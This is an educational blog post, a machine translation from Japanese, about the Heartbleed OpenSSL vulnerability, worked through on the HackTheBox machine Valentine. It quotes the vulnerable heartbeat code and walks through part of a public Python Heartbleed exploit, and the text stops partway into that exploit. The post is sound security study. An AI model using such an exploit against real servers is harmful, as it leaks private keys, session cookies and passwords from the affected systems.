@@ -1,0 +1,436 @@
+<!DOCTYPE html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1"><title>Learning the Heartbleed Vulnerability with HackTheBox &quot;Valentine&quot; | かえるのひみつきち</title><meta name="description" content="A deep-dive into the Heartbleed vulnerability (CVE-2014-0160) through the HackTheBox retired machine 'Valentine'."><link rel="canonical" href="https://kashiwaba-yuki.com/hackthebox-linux-valentine-en/"><meta name="giscus:backlink" content="https://kashiwaba-yuki.com/hackthebox-linux-valentine-en/"><link rel="icon" type="image/png" href="/icon.png"><link rel="apple-touch-icon" href="/icon.png"><link rel="alternate" type="application/rss+xml" title="かえるのひみつきち" href="/rss.xml"><meta property="og:title" content="Learning the Heartbleed Vulnerability with HackTheBox &quot;Valentine&quot; | かえるのひみつきち"><meta property="og:description" content="A deep-dive into the Heartbleed vulnerability (CVE-2014-0160) through the HackTheBox retired machine 'Valentine'."><meta property="og:site_name" content="かえるのひみつきち"><meta property="og:url" content="https://kashiwaba-yuki.com/hackthebox-linux-valentine-en/"><meta property="og:image" content="https://kashiwaba-yuki.com/media/cards/no-image.png"><meta property="og:type" content="article"><script>
+      try {
+        if (localStorage.getItem('theme') === 'dark') document.documentElement.dataset.theme = 'dark';
+      } catch {}
+    </script><link rel="stylesheet" href="/_astro/_..DrhQLvix.css"><link rel="stylesheet" href="/_astro/Layout.GfBs9s8v.css"></head><body><a class="skip" href="#main">Skip to content</a><header class="site-header" id="top"><div class="wrap topbar"><a href="/" class="brand" aria-label="かえるのひみつきち"><img class="site-icon" src="/icon.png" width="50" height="50" alt=""></a><nav id="navigation" aria-label="Main"><a lang="en" href="/">Home</a><a lang="en" href="/tags/">Tags</a><a lang="en" href="/archive/">Archive</a><a lang="en" href="/about/">Profile</a></nav><div class="tools"><button class="search-opener" aria-label="Search articles" aria-haspopup="dialog"><svg xmlns="http://www.w3.org/2000/svg" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-search" aria-hidden="true"><path d="m21 21-4.34-4.34"></path><circle cx="11" cy="11" r="8"></circle></svg><span>Search articles</span><kbd>/</kbd></button><a class="language" href="/"><svg xmlns="http://www.w3.org/2000/svg" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-globe" aria-hidden="true"><circle cx="12" cy="12" r="10"></circle><path d="M12 2a14.5 14.5 0 0 0 0 20 14.5 14.5 0 0 0 0-20"></path><path d="M2 12h20"></path></svg>日本語</a><button class="icon-button theme" aria-label="Dark mode"><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-moon moon" aria-hidden="true"><path d="M20.985 12.486a9 9 0 1 1-9.473-9.472c.405-.022.617.46.402.803a6 6 0 0 0 8.268 8.268c.344-.215.825-.004.803.401"></path></svg><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-sun sun" aria-hidden="true"><circle cx="12" cy="12" r="4"></circle><path d="M12 2v2"></path><path d="M12 20v2"></path><path d="m4.93 4.93 1.41 1.41"></path><path d="m17.66 17.66 1.41 1.41"></path><path d="M2 12h2"></path><path d="M20 12h2"></path><path d="m6.34 17.66-1.41 1.41"></path><path d="m19.07 4.93-1.41 1.41"></path></svg></button><button class="icon-button nav-toggle" aria-label="Menu" aria-expanded="false" aria-controls="navigation"><svg xmlns="http://www.w3.org/2000/svg" width="23" height="23" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-menu" aria-hidden="true"><path d="M4 5h16"></path><path d="M4 12h16"></path><path d="M4 19h16"></path></svg></button></div></div></header><main id="main"><article class="reading"><a class="back" href="/tag/english/"><svg xmlns="http://www.w3.org/2000/svg" width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-left" aria-hidden="true"><path d="m12 19-7-7 7-7"></path><path d="M19 12H5"></path></svg> All articles</a><header><h1>Learning the Heartbleed Vulnerability with HackTheBox &quot;Valentine&quot;</h1><time datetime="2021-10-04T00:00:00.000Z"><svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-calendar-days" aria-hidden="true"><path d="M8 2v3"></path><path d="M16 2v3"></path><rect x="3" y="3" width="18" height="18" rx="2"></rect><path d="M3 9h18"></path><path d="M8 13h.01"></path><path d="M12 13h.01"></path><path d="M16 13h.01"></path><path d="M8 17h.01"></path><path d="M12 17h.01"></path><path d="M16 17h.01"></path></svg> 2021.10.04</time><div class="chips"><a href="/tag/hack-the-box-en/">HackTheBox (en)</a><a href="/tag/linux-en/">Linux (en)</a><a href="/tag/easy-box-en/">EasyBox (en)</a><a href="/tag/english/">English</a></div></header><details class="toc" open><summary>Contents</summary><a href="#about-this-article">About This Article</a><a href="#table-of-contents">Table of Contents</a><a class="nested" href="#theme-of-this-article">Theme of This Article</a><a href="#what-is-heartbleed-cve-2014-0160">What is Heartbleed (CVE-2014-0160)?</a><a class="nested" href="#many-attacks-observed-in-japan-too">Many Attacks Observed in Japan Too</a><a class="nested" href="#the-heartbleed-mechanism">The Heartbleed Mechanism</a><a href="#reading-the-problematic-openssl-code">Reading the Problematic OpenSSL Code</a><a class="nested" href="#1-retrieve-the-first-byte-of-received-data-as-hbtype">1. Retrieve the first byte of received data as hbtype</a><a class="nested" href="#2-retrieve-bytes-23-of-received-data-as-payload-payload-length">2. Retrieve bytes 2–3 of received data as payload (payload length)</a><a href="#solving-hackthebox-valentine">Solving HackTheBox [Valentine]</a><a href="#reading-the-heartbleed-exploit-code">Reading the Heartbleed Exploit Code</a><a class="nested" href="#main-function">main function</a><a class="nested" href="#create_hello-function">create_hello function</a><a class="nested" href="#recvmsg-function">recvmsg function</a><a class="nested" href="#create_hb-function">create_hb function</a><a href="#bonus-building-a-vulnerable-openssl">Bonus: Building a Vulnerable OpenSSL</a><a href="#bonus-confirming-heartbeat-requests-and-responses">Bonus: Confirming Heartbeat Requests and Responses</a><a href="#summary">Summary</a><a href="#references">References</a><a class="nested" href="#books">Books</a><a class="nested" href="#web">Web</a></details><div class="prose"><blockquote>
+<p>This page has been machine-translated from the <a href="/hackthebox-linux-valentine">original page</a>.</p>
+</blockquote>
+<p>I enjoy studying security using "Hack The Box," a penetration testing learning platform.
+My Hack The Box rank at the time of writing is ProHacker.</p>
+<img src="http://www.hackthebox.eu/badge/image/327080" alt="Hack The Box">
+<p>In this article, I summarize what I learned about attacking the "Heartbleed (CVE-2014-0160)" vulnerability and how to remediate it for improved security, through solving a HackTheBox machine.</p>
+<p>"Valentine," the machine I tackled this time, is the first machine I ever solved on HackTheBox.
+At the time I solved it with almost no knowledge, following along with a writeup, and I always regretted never fully understanding the exploitation of "Heartbleed (CVE-2014-0160)."</p>
+<p>That's why I wrote this article — I wanted to properly understand Heartbleed exploitation.</p>
+<!-- omit in toc -->
+<h2 id="about-this-article">About This Article</h2>
+<p><strong>The content of this article is not intended to promote acts that violate social order.</strong></p>
+<p>Please be aware in advance that attempting to attack environments other than your own or environments for which you have permission may violate the "Act on Prohibition of Unauthorized Computer Access" (Unauthorized Access Prohibition Act).</p>
+<p>All opinions expressed are my own and do not represent those of any organization I belong to.</p>
+<!-- omit in toc -->
+<h2 id="table-of-contents">Table of Contents</h2>
+<ul>
+<li><a href="#what-is-heartbleed-cve-2014-0160">What is Heartbleed (CVE-2014-0160)?</a></li>
+<li><a href="#many-attacks-observed-in-japan-too">Many Attacks Observed in Japan Too</a></li>
+<li><a href="#the-heartbleed-mechanism">The Heartbleed Mechanism</a></li>
+<li><a href="#reading-the-problematic-openssl-code">Reading the Problematic OpenSSL Code</a></li>
+<li><a href="#1-retrieve-the-first-byte-of-received-data-as-hbtype">1. Retrieve the first byte of received data as hbtype</a></li>
+<li><a href="#2-retrieve-bytes-23-of-received-data-as-payload-payload-length">2. Retrieve bytes 2–3 of received data as payload (payload length)</a></li>
+<li><a href="#solving-hackthebox-valentine">Solving HackTheBox [Valentine]</a></li>
+<li><a href="#reading-the-heartbleed-exploit-code">Reading the Heartbleed Exploit Code</a></li>
+<li><a href="#main-function">main function</a></li>
+<li><a href="#1-receiving-arguments">1. Receiving arguments</a></li>
+<li><a href="#2-establish-connections-for-each-version-and-execute-create_hello">2. Establish connections for each version and execute create_hello</a></li>
+<li><a href="#3-various-response-checks">3. Various response checks</a></li>
+<li><a href="#4-sending-the-exploit">4. Sending the exploit</a></li>
+<li><a href="#create_hello-function">create_hello function</a></li>
+<li><a href="#recvmsg-function">recvmsg function</a></li>
+<li><a href="#create_hb-function">create_hb function</a></li>
+<li><a href="#bonus-building-a-vulnerable-openssl">Bonus: Building a Vulnerable OpenSSL</a></li>
+<li><a href="#bonus-confirming-heartbeat-requests-and-responses">Bonus: Confirming Heartbeat Requests and Responses</a></li>
+<li><a href="#summary">Summary</a></li>
+<li><a href="#references">References</a></li>
+<li><a href="#books">Books</a></li>
+<li><a href="#web">Web</a></li>
+</ul>
+<h3 id="theme-of-this-article">Theme of This Article</h3>
+<p>The theme of this article is to learn the details of the vulnerability through reproducing "Heartbleed (CVE-2014-0160)."
+Therefore, please note that this is not a pure writeup.</p>
+<h2 id="what-is-heartbleed-cve-2014-0160">What is Heartbleed (CVE-2014-0160)?</h2>
+<p>"Heartbleed" is the name of an OpenSSL vulnerability discovered in 2014 that caused widespread damage.
+At the time, vulnerable versions of OpenSSL were widely deployed, which is why it resulted in real damage worldwide.</p>
+<blockquote>
+<p>Heartbleed is a software bug in the open-source cryptographic library OpenSSL, discovered in April 2014. At the time, about 17% (~500,000) of web servers on the internet with certificates issued by trusted certificate authorities had the vulnerable Heartbeat extension enabled, potentially allowing server private keys, user session cookies, and passwords to be stolen.</p>
+<p><a href="https://en.wikipedia.org/wiki/Heartbleed">Heartbleed - Wikipedia</a></p>
+</blockquote>
+<h3 id="many-attacks-observed-in-japan-too">Many Attacks Observed in Japan Too</h3>
+<ul>
+<li><a href="https://www.sbbit.jp/article/cont1/27881">Mitsubishi UFJ NICOS also reported damage — What Heartbleed means for businesses | Business+IT</a></li>
+<li><a href="https://enterprisezine.jp/iti/detail/6110">Heartbleed attacks exceeded 1 million in one week after disclosure — IBM Japan Tokyo SOC H1 2014 Report | EnterpriseZine</a></li>
+</ul>
+<h3 id="the-heartbleed-mechanism">The Heartbleed Mechanism</h3>
+<p>To actually perform the attack, we need to understand how the Heartbleed vulnerability is exploited.</p>
+<p><strong>Heartbleed exploits a bug in the "heartbeat" feature, introduced in OpenSSL 1.0.1, which is used to check that the communication peer is still running.</strong></p>
+<p>In the "heartbeat" feature, confirmation data up to 64KB is sent to verify SSL connectivity.
+The receiving side uses that data as-is in its response, and the sender confirms operation by receiving the response.</p>
+<p>The issue here is that <strong>the receiving side does not validate the size of the confirmation data</strong>.</p>
+<p>This bug causes a problem where <strong>setting a payload length larger than what was actually sent causes memory beyond the payload buffer to be read and returned in the heartbeat response</strong>.</p>
+<p>By exploiting this, server information can be extracted in unintended ways.
+The frightening aspect of this vulnerability is not only that server information (including private keys) may leak, but also that traces of the information disclosure are difficult to detect.</p>
+<p>For users, there is essentially no recourse other than assuming a data breach occurred and changing passwords and similar credentials.</p>
+<h2 id="reading-the-problematic-openssl-code">Reading the Problematic OpenSSL Code</h2>
+<p>According to <a href="https://www.ipa.go.jp/security/ciadr/vul/20140408-openssl.html">IPA: About Countermeasures for OpenSSL Vulnerability (CVE-2014-0160)</a>, the following versions of OpenSSL are affected:</p>
+<ul>
+<li>OpenSSL 1.0.1 through 1.0.1f</li>
+<li>OpenSSL 1.0.2-beta through 1.0.2-beta1</li>
+</ul>
+<p>So I decided to read the problematic code from <a href="https://github.com/openssl/openssl">openssl/openssl: TLS/SSL and crypto library</a>.</p>
+<p>After cloning the OpenSSL repository, running <code>git checkout refs/tags/OpenSSL_1_0_1f</code> moves you to the problematic branch.</p>
+<p>Searching the old source code for the string "heartbeat" revealed the problematic function.</p>
+<p>Let's read through this problematic code now.</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"># t1_lib.c
+
+<span style="color:var(--astro-code-token-keyword)">#ifndef</span> <span style="color:var(--astro-code-token-function)">OPENSSL_NO_HEARTBEATS</span>
+<span style="color:var(--astro-code-token-keyword)">int</span> <span style="color:var(--astro-code-token-function)">tls1_process_heartbeat</span>(SSL <span style="color:var(--astro-code-token-keyword)">*</span>s)
+{
+<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">char</span> <span style="color:var(--astro-code-token-keyword)">*</span>p <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">&amp;</span><span style="color:var(--astro-code-token-constant)">s</span><span style="color:var(--astro-code-token-punctuation)">-&gt;</span><span style="color:var(--astro-code-token-constant)">s3</span><span style="color:var(--astro-code-token-punctuation)">-&gt;</span>rrec.data[<span style="color:var(--astro-code-token-constant)">0</span>]<span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-keyword)">*</span>pl;
+<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">short</span> hbtype;
+<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">int</span> payload;
+<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">int</span> padding <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">16</span>;<span style="color:var(--astro-code-token-comment)"> /* Use minimum padding */</span>
+
+<span style="color:var(--astro-code-token-comment)">/* Read type and payload length first */</span>
+    <span style="color:var(--astro-code-token-comment)">// 1. Retrieve the first byte of received data as hbtype</span>
+hbtype <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">*</span>p<span style="color:var(--astro-code-token-keyword)">++</span>;
+    
+    <span style="color:var(--astro-code-token-comment)">// 2. Retrieve bytes 2-3 of received data as payload (payload length)</span>
+<span style="color:var(--astro-code-token-function)">n2s(p</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> payload)</span>;
+pl <span style="color:var(--astro-code-token-keyword)">=</span> p;
+...
+    <span style="color:var(--astro-code-token-keyword)">if</span> (hbtype <span style="color:var(--astro-code-token-keyword)">==</span> TLS1_HB_REQUEST)
+{
+        ...
+buffer <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">OPENSSL_malloc(</span><span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-function)"> </span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-function)"> </span><span style="color:var(--astro-code-token-constant)">2</span><span style="color:var(--astro-code-token-function)"> </span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-function)"> payload </span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-function)"> padding)</span>;
+bp <span style="color:var(--astro-code-token-keyword)">=</span> buffer;
+
+<span style="color:var(--astro-code-token-comment)">/* Enter response type, length and copy payload */</span>
+<span style="color:var(--astro-code-token-keyword)">*</span>bp<span style="color:var(--astro-code-token-keyword)">++</span> <span style="color:var(--astro-code-token-keyword)">=</span> TLS1_HB_RESPONSE;
+<span style="color:var(--astro-code-token-function)">s2n(payload</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> bp)</span>;
+        
+        <span style="color:var(--astro-code-token-comment)">// 3. memcpy - reads information beyond the intended address</span>
+<span style="color:var(--astro-code-token-function)">memcpy(bp</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> pl</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> payload)</span>;
+bp <span style="color:var(--astro-code-token-keyword)">+=</span> payload;
+
+...
+</code></pre>
+<p>I have added comments for readability.</p>
+<p>Here are the items to examine next.</p>
+<h3 id="1-retrieve-the-first-byte-of-received-data-as-hbtype">1. Retrieve the first byte of received data as hbtype</h3>
+<p><strong>The first byte of the heartbeat data contains a number indicating whether the data is a request or a response</strong>, and this is retrieved.
+Specifically, it is defined in ssl_3.h as follows:</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c">; ssl_3.h
+<span style="color:var(--astro-code-token-keyword)">#define</span> <span style="color:var(--astro-code-token-function)">TLS1_HB_REQUEST1</span>
+<span style="color:var(--astro-code-token-keyword)">#define</span> <span style="color:var(--astro-code-token-function)">TLS1_HB_RESPONSE2</span>
+</code></pre>
+<h3 id="2-retrieve-bytes-23-of-received-data-as-payload-payload-length">2. Retrieve bytes 2–3 of received data as payload (payload length)</h3>
+<p>Next, bytes 2 and 3 of the received data are retrieved using the <code>n2s()</code> macro and stored in <code>payload</code>.</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"><span style="color:var(--astro-code-token-keyword)">#define</span> <span style="color:var(--astro-code-token-function)">n2s</span>(c<span style="color:var(--astro-code-token-punctuation)">,</span>s)( ( s <span style="color:var(--astro-code-token-keyword)">=</span> (((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">int</span>)(c[<span style="color:var(--astro-code-token-constant)">0</span>]))<span style="color:var(--astro-code-token-keyword)">&lt;&lt;</span> <span style="color:var(--astro-code-token-constant)">8</span>) <span style="color:var(--astro-code-token-keyword)">|</span> (((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">int</span>)(c[<span style="color:var(--astro-code-token-constant)">1</span>]))) ) <span style="color:var(--astro-code-token-punctuation)">,</span> c<span style="color:var(--astro-code-token-keyword)">+=</span><span style="color:var(--astro-code-token-constant)">2</span>)
+</code></pre>
+<p>I wondered why this was being done. It turns out that <strong>bytes 2 and 3 of the received data contain the total length of the payload</strong>.
+Reference: <a href="https://stackabuse.com/heartbleed-bug-explained/">Heartbleed Bug Explained</a></p>
+<p>In other words, passing this payload length directly to memcpy without validation causes information from unintended memory regions to be included in the response.
+Reference: <a href="https://www.jpcert.or.jp/sc-rules/c-arr33-c.html">ARR33-C. Guarantee that copies are made into storage of sufficient size</a></p>
+<p>With this, we have a rough understanding of the vulnerability mechanism, but one question remains:
+<strong>Why is the maximum amount of information obtainable in a single Heartbleed exploit said to be 64KB?</strong></p>
+<p>This is because the payload length field is 2 bytes.
+The maximum value that can be inserted into a 2-byte payload length field in hexadecimal is FFFF.</p>
+<p>Since 2 bytes = 16 bits can represent addresses up to 64KB, <strong>the maximum information retrievable in one Heartbleed exploit is also 64KB</strong>.</p>
+<h2 id="solving-hackthebox-valentine">Solving HackTheBox [Valentine]</h2>
+<p>Now that we have a grasp of Heartbleed, let's actually exploit this vulnerability to solve the HackTheBox Easy machine Valentine.</p>
+<p>However, since the theme this time is to reproduce the Heartbleed attack, I'll skip most of the machine-solving procedure.
+For detailed machine solution steps, I recommend <a href="https://qiita.com/yukitsukai47/items/e59407abd1e76fa48a24">Hack The Box[Valentine] -Writeup- - Qiita</a> by <a href="https://qiita.com/yukitsukai47">yukitsukai47</a>, which is very clear.</p>
+<h2 id="reading-the-heartbleed-exploit-code">Reading the Heartbleed Exploit Code</h2>
+<p>I'd like to understand the actual exploitation method by looking at publicly available exploit code.</p>
+<p>The exploit code is based on <a href="https://www.exploit-db.com/exploits/32764">exploit-db.com/exploits/32764</a>.</p>
+<p>I won't paste the entire code here, so please refer to that page as needed.</p>
+<h3 id="main-function">main function</h3>
+<p>Let me start by reading the main function to get a sense of the attack flow.</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python"><span style="color:var(--astro-code-token-keyword)">def</span> <span style="color:var(--astro-code-token-function)">main</span>():
+    <span style="color:var(--astro-code-token-comment)"># 1. Receiving arguments</span>
+opts<span style="color:var(--astro-code-token-punctuation)">,</span> args <span style="color:var(--astro-code-token-keyword)">=</span> options<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">parse_args</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+<span style="color:var(--astro-code-token-keyword)">if</span> <span style="color:var(--astro-code-token-function)">len</span><span style="color:var(--astro-code-token-punctuation)">(args)</span> <span style="color:var(--astro-code-token-keyword)">&lt;</span> <span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-punctuation)">:</span>
+options<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">print_help</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+<span style="color:var(--astro-code-token-keyword)">return</span>
+    
+    <span style="color:var(--astro-code-token-comment)"># 2. Establish connections for each version and execute create_hello</span>
+<span style="color:var(--astro-code-token-keyword)">for</span> i <span style="color:var(--astro-code-token-keyword)">in</span> <span style="color:var(--astro-code-token-function)">range</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-function)">len</span><span style="color:var(--astro-code-token-punctuation)">(version)):</span>
+<span style="color:var(--astro-code-token-function)">print</span> <span style="color:var(--astro-code-token-string-expression)">'Trying '</span> <span style="color:var(--astro-code-token-keyword)">+</span> version<span style="color:var(--astro-code-token-punctuation)">[</span>i<span style="color:var(--astro-code-token-punctuation)">]</span>[<span style="color:var(--astro-code-token-constant)">0</span>] <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-string-expression)">'...'</span>
+s <span style="color:var(--astro-code-token-keyword)">=</span> socket<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">socket</span><span style="color:var(--astro-code-token-punctuation)">(socket.AF_INET, socket.SOCK_STREAM)</span>
+<span style="color:var(--astro-code-token-function)">print</span> <span style="color:var(--astro-code-token-string-expression)">'Connecting...'</span>
+sys<span style="color:var(--astro-code-token-punctuation)">.</span>stdout<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">flush</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+s<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">connect</span><span style="color:var(--astro-code-token-punctuation)">((args[</span><span style="color:var(--astro-code-token-constant)">0</span><span style="color:var(--astro-code-token-punctuation)">], opts.port))</span>
+<span style="color:var(--astro-code-token-function)">print</span> <span style="color:var(--astro-code-token-string-expression)">'Sending Client Hello...'</span>
+sys<span style="color:var(--astro-code-token-punctuation)">.</span>stdout<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">flush</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+s<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">send</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-function)">create_hello</span><span style="color:var(--astro-code-token-punctuation)">(version[i][</span><span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-punctuation)">]))</span>
+<span style="color:var(--astro-code-token-function)">print</span> <span style="color:var(--astro-code-token-string-expression)">'Waiting for Server Hello...'</span>
+sys<span style="color:var(--astro-code-token-punctuation)">.</span>stdout<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">flush</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+        
+        <span style="color:var(--astro-code-token-comment)"># 3. Various response checks</span>
+<span style="color:var(--astro-code-token-keyword)">while</span> <span style="color:var(--astro-code-token-constant)">True</span><span style="color:var(--astro-code-token-punctuation)">:</span>
+typ<span style="color:var(--astro-code-token-punctuation)">,</span> ver<span style="color:var(--astro-code-token-punctuation)">,</span> pay <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">recvmsg</span><span style="color:var(--astro-code-token-punctuation)">(s)</span>
+<span style="color:var(--astro-code-token-keyword)">if</span> typ <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-constant)">None</span><span style="color:var(--astro-code-token-punctuation)">:</span>
+<span style="color:var(--astro-code-token-function)">print</span> <span style="color:var(--astro-code-token-string-expression)">'Server closed connection without sending Server Hello.'</span>
+<span style="color:var(--astro-code-token-keyword)">return</span>
+<span style="color:var(--astro-code-token-comment)"># Look for server hello done message.</span>
+<span style="color:var(--astro-code-token-keyword)">if</span> typ <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-constant)">22</span> <span style="color:var(--astro-code-token-keyword)">and</span> <span style="color:var(--astro-code-token-function)">ord</span><span style="color:var(--astro-code-token-punctuation)">(pay[</span><span style="color:var(--astro-code-token-constant)">0</span><span style="color:var(--astro-code-token-punctuation)">])</span> <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">0E</span><span style="color:var(--astro-code-token-punctuation)">:</span>
+<span style="color:var(--astro-code-token-keyword)">break</span>
+                
+<span style="color:var(--astro-code-token-comment)"># 4. Sending the exploit</span>
+<span style="color:var(--astro-code-token-function)">print</span> <span style="color:var(--astro-code-token-string-expression)">'Sending heartbeat request...'</span>
+sys<span style="color:var(--astro-code-token-punctuation)">.</span>stdout<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">flush</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+s<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">send</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-function)">create_hb</span><span style="color:var(--astro-code-token-punctuation)">(version[i][</span><span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-punctuation)">]))</span>
+<span style="color:var(--astro-code-token-keyword)">if</span> <span style="color:var(--astro-code-token-function)">hit_hb</span><span style="color:var(--astro-code-token-punctuation)">(s,</span><span style="color:var(--astro-code-token-function)">create_hb</span><span style="color:var(--astro-code-token-punctuation)">(version[i][</span><span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-punctuation)">])):</span>
+<span style="color:var(--astro-code-token-comment)">#Stop if vulnerable</span>
+<span style="color:var(--astro-code-token-keyword)">break</span>
+
+<span style="color:var(--astro-code-token-keyword)">if</span> <span style="color:var(--astro-code-token-constant)">__name__</span> <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-string-expression)">'__main__'</span><span style="color:var(--astro-code-token-punctuation)">:</span>
+<span style="color:var(--astro-code-token-function)">main</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+</code></pre>
+<h4 id="1-receiving-arguments">1. Receiving arguments</h4>
+<p>Execution without arguments is not possible.
+Arguments must specify the IP address of the target.</p>
+<h4 id="2-establish-connections-for-each-version-and-execute-create_hello">2. Establish connections for each version and execute create_hello</h4>
+<p>It runs <code>create_hello(version)</code> for each version in a pre-defined version list.
+<code>create_hello(version)</code> is described <a href="#create_hello-function">later</a>.</p>
+<h4 id="3-various-response-checks">3. Various response checks</h4>
+<p>If each value from <code>recvmsg(s)</code> satisfies <code>typ == 22 and ord(pay[0]) == 0x0E</code>, it is treated as a received ServerHello and proceeds to send the payload.</p>
+<p><code>recvmsg(s)</code> is also described <a href="#recvmsg-function">later</a>.</p>
+<h4 id="4-sending-the-exploit">4. Sending the exploit</h4>
+<p>Once the connection is confirmed, it sends the attack packet using <code>create_hb(version[i][1])</code> and displays the information from the response packet.</p>
+<p><code>create_hb(version[i][1])</code> is also described <a href="#create_hb-function">later</a>.</p>
+<h3 id="create_hello-function">create_hello function</h3>
+<p>Let's look at each function's processing.</p>
+<p>First is the create_hello function.</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python"><span style="color:var(--astro-code-token-keyword)">def</span> <span style="color:var(--astro-code-token-function)">h2bin</span>(<span style="color:var(--astro-code-token-parameter)">x</span>):
+<span style="color:var(--astro-code-token-keyword)">return</span> x<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">replace</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">' '</span><span style="color:var(--astro-code-token-punctuation)">, </span><span style="color:var(--astro-code-token-string-expression)">''</span><span style="color:var(--astro-code-token-punctuation)">).</span><span style="color:var(--astro-code-token-function)">replace</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">'\n'</span><span style="color:var(--astro-code-token-punctuation)">, </span><span style="color:var(--astro-code-token-string-expression)">''</span><span style="color:var(--astro-code-token-punctuation)">).</span><span style="color:var(--astro-code-token-function)">decode</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">'hex'</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+
+<span style="color:var(--astro-code-token-keyword)">def</span> <span style="color:var(--astro-code-token-function)">create_hello</span>(<span style="color:var(--astro-code-token-parameter)">version</span>):
